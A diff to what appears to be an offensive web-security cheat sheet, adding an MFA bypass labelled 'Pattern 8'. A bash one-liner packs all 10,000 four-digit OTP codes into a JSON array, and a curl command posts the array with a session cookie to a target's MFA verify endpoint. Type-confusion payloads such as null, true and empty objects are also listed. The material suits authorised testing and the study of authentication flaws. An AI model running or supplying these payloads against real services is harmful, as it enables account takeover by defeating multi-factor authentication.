@@ -127,6 +127,15 @@ async def race():
 asyncio.run(race())
 ```
 
+### Pattern 8: OTP as Array / Type Swap (one request)
+```bash
+seq -f '"%04g"' 0 9999 | paste -sd, | sed 's/^/{"otp":[/;s/$/]}/' > otp.json
+curl -s -X POST https://target.com/api/mfa/verify -H 'Content-Type: application/json' \
+  -b 'session=YOUR_SESSION' --data @otp.json
+# Also: {"otp":null} {"otp":true} {"otp":{}} {"otp":""}
+# Empty-storage race → null match: web2-vuln-classes mfa-bypass P9
+```
+
 ---
 
 ## SAML ATTACKS
